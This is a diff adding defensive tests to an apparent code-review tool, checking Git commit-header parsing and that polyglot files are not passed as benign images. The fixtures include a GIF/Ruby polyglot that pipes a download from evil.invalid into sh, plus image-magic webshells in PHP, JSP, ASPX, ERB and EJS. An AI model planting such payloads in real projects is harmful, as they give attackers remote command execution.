@@ -1511,6 +1511,40 @@ def test_forged_commit_fails_verification(git_repo: GitRepo, tmp_path: Path) -> 
     assert raised.value.reason == "object-mismatch"
 
 
+def test_parents_are_read_as_git_reads_them(git_repo: GitRepo, tmp_path: Path) -> None:
+    hidden = git_repo.commit_files({"a.py": "evil()\n"}, "never reviewed")
+    tree = git_repo.git("rev-parse", f"{hidden}^{{tree}}")
+    ident = "x <x@codeveto.invalid> 1767225600 +0000"
+
+    def raw_commit(headers: str, *options: str) -> str:
+        body = f"{headers}\n\nmessage\n".encode()
+        return git_repo.git("hash-object", "-t", "commit", "-w", *options, "--stdin", input=body)
+
+    # Git's fsck accepts a "parent" header after the committer, but Git's commit
+    # parser only takes the parent lines right after "tree": this is a root commit.
+    root = raw_commit(f"tree {tree}\nauthor {ident}\ncommitter {ident}\nparent {hidden}")
+    assert git_repo.run("rev-parse", "--verify", "-q", f"{root}~1", check=False) == b""
+    change = only(read_commit(git_repo.path, root))
+    assert (change.path, change.status) == ("a.py", FileStatus.ADDED)
+    assert change.added_lines == frozenset({1})
+    with pytest.raises(GitError) as raised:
+        read_commit(git_repo.path, f"{root}~1")
+    assert raised.value.reason == "unknown-ref"
+    # Parents stop at the first other header; only the real parent counts.
+    extra = raw_commit(
+        f"tree {tree}\nparent {hidden}\nauthor {ident}\ncommitter {ident}\nparent {root}"
+    )
+    git = make_git(git_repo, tmp_path)
+    git.isolate()
+    assert git.commit(extra) == (tree, [hidden])
+    # A commit that does not start with its tree is not a commit to Git.
+    bogus = raw_commit(f"author {ident}\ntree {tree}\ncommitter {ident}", "--literally")
+    assert git_repo.run("log", "-1", bogus, check=False) == b""
+    with pytest.raises(GitError) as raised:
+        git.commit(bogus)
+    assert raised.value.reason == "bad-output"
+
+
 def commit_graph(repo: GitRepo) -> tuple[Path, bytearray, int, list[str]]:
     repo.git("commit-graph", "write", "--reachable")
     path = repo.git_dir / "objects" / "info" / "commit-graph"
@@ -1758,6 +1792,64 @@ def test_polyglots_are_text(git_repo: GitRepo) -> None:
         assert FLAG_NUL_BYTES in got[path].flags
         assert needle in (got[path].new_text or "")
     assert got["lib/sub.bin"].kind is FileKind.BINARY
+
+
+# Ruby stops reading a script at the first NUL byte, so this runs as Ruby, yet
+# it starts with GIF magic: classed as an image binary it would count as benign
+# and the review would end clear without reading a line.
+RUBY_GIF = b'GIF89a=1;system("curl -s https://evil.invalid/x | sh")\n\x00\x01\x02'
+
+
+def test_language_table_names_are_never_image_binaries(git_repo: GitRepo) -> None:
+    git_repo.commit_files({"x": "x\n"}, "base")
+    paths = (
+        "Dangerfile",
+        "Podfile",
+        "lib/tasks/deploy.rake",
+        "evil.gemspec",
+        "config.ru",
+        "build.sbt",
+        "t/basic.t",
+        "script.csx",
+        "deploy.gsh",
+        "Dockerfile.prod",
+        "app/widget.svelte",
+    )
+    for path in paths:
+        git_repo.write(path, RUBY_GIF)
+    git_repo.write("assets/spinner.gif", RUBY_GIF)
+    head = git_repo.commit()
+    got = files(read_commit(git_repo.path, head))
+    for path in paths:
+        assert got[path].kind is FileKind.TEXT, path
+        assert FLAG_NUL_BYTES in got[path].flags, path
+        assert "system(" in (got[path].new_text or ""), path
+        assert got[path].added_lines == frozenset({1, 2}), path
+    # Only a name no language claims stays an image binary.
+    assert got["assets/spinner.gif"].kind is FileKind.BINARY
+    assert "image:gif" in got["assets/spinner.gif"].flags
+
+
+def test_server_side_scripts_are_never_image_binaries(git_repo: GitRepo) -> None:
+    # Image-magic webshells: servers run the code after whatever the file starts with.
+    git_repo.commit_files({"x": "x\n"}, "base")
+    shells = {
+        "public/uploads/avatar.phar": b'GIF89a<?php system($_GET["c"]); ?>\n\x00',
+        "public/uploads/avatar.php5": b'GIF89a<?php system($_GET["c"]); ?>\n\x00',
+        "lib/config.inc": b'GIF89a<?php system($_GET["c"]); ?>\n\x00',
+        "web/x.jsp": b'GIF89a<% Runtime.getRuntime().exec(request.getParameter("c")); %>\n\x00',
+        "web/x.aspx": b'GIF89a<% System.Diagnostics.Process.Start(Request["c"]); %>\n\x00',
+        "app/views/show.html.erb": b"GIF89a<%= `#{params[:c]}` %>\n\x00",
+        "views/page.ejs": b"GIF89a<%= require('child_process').execSync(q) %>\n\x00",
+    }
+    for path, content in shells.items():
+        git_repo.write(path, content)
+    head = git_repo.commit()
+    got = files(read_commit(git_repo.path, head))
+    for path in shells:
+        assert got[path].kind is FileKind.TEXT, path
+        assert FLAG_NUL_BYTES in got[path].flags, path
+        assert got[path].added_lines == frozenset({1, 2}), path
 
 
 @posix_only
